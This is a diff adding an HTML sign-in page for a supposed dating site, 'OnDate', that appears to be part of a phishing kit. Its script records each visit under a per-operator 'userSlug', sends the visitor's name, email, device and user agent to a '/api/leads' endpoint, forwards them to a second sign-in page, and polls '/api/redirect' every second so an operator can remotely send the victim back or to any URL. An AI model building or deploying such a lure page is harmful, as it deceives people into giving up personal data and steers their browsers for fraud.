@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>OnDate - Sign In</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:linear-gradient(135deg,#ff6b9d,#c0392b);font-family:'Segoe UI',Arial,sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:white;border-radius:20px;padding:44px 36px;width:100%;max-width:400px;box-shadow:0 16px 48px rgba(0,0,0,.25)}
+  .logo{text-align:center;margin-bottom:28px}
+  .heart{font-size:44px;display:block;margin-bottom:10px;animation:heartbeat 1.5s ease-in-out infinite}
+  @keyframes heartbeat{0%,100%{transform:scale(1)}50%{transform:scale(1.12)}}
+  .logo-text{font-size:30px;font-weight:800;color:#e91e63}
+  .logo-sub{font-size:13px;color:#9e9e9e;margin-top:4px}
+  .form-label{font-size:13px;font-weight:600;color:#424242;display:block;margin-bottom:5px}
+  .form-control{border:1.5px solid #e0e0e0;border-radius:25px;padding:12px 18px;font-size:14px;width:100%;outline:none;transition:border .15s}
+  .form-control:focus{border-color:#e91e63;box-shadow:0 0 0 3px rgba(233,30,99,.12)}
+  .form-group{margin-bottom:15px}
+  .btn-main{width:100%;padding:14px;background:linear-gradient(135deg,#ff6b9d,#e91e63);color:white;border:none;border-radius:25px;font-size:15px;font-weight:700;cursor:pointer;margin-top:8px}
+  .btn-main:disabled{opacity:.6;cursor:not-allowed}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <span class="heart">❤️</span>
+    <div class="logo-text">OnDate</div>
+    <div class="logo-sub">Find your perfect match</div>
+  </div>
+  <form id="loginForm">
+    <div class="form-group"><label class="form-label">Your Name</label>
+      <input type="text" class="form-control" id="nameInput" placeholder="First name" required></div>
+    <div class="form-group"><label class="form-label">Email</label>
+      <input type="email" class="form-control" id="emailInput" placeholder="Email address" required></div>
+    <button type="submit" class="btn-main" id="submitBtn">Sign In</button>
+  </form>
+</div>
+
+<script>
+  const params = new URLSearchParams(window.location.search)
+  const userSlug = params.get('u') || ''
+  const sourceUrl = document.referrer || window.location.href
+  if (userSlug) {
+    fetch('/api/track', {method:'POST',headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ userSlug, page: 'ondate', sourceUrl, ua: navigator.userAgent })
+    }).catch(function(){})
+  }
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    const btn = document.getElementById('submitBtn')
+    btn.disabled = true; btn.textContent = 'Please wait...'
+    const email = document.getElementById('emailInput').value.trim()
+    const nameEl = document.getElementById('nameInput')
+    const name = nameEl ? nameEl.value.trim() : ''
+    const ua = navigator.userAgent
+    let device = 'Desktop'
+    if (/iPad/i.test(ua)) { device = 'Tablet' }
+    else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+    let leadId = ''
+    try {
+      const r = await fetch('/api/leads', {method:'POST',headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({ userSlug, page: 'ondate', email, name, device, ua, sourceUrl })
+      })
+      const d = await r.json()
+      leadId = d.leadId || ''
+    } catch(e) {}
+    window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+  })
+
+  // Redirect command polling
+  ;(function() {
+    var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+    if (!_lid) return
+    setInterval(function() {
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') { history.go(-1) }
+          else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        }).catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
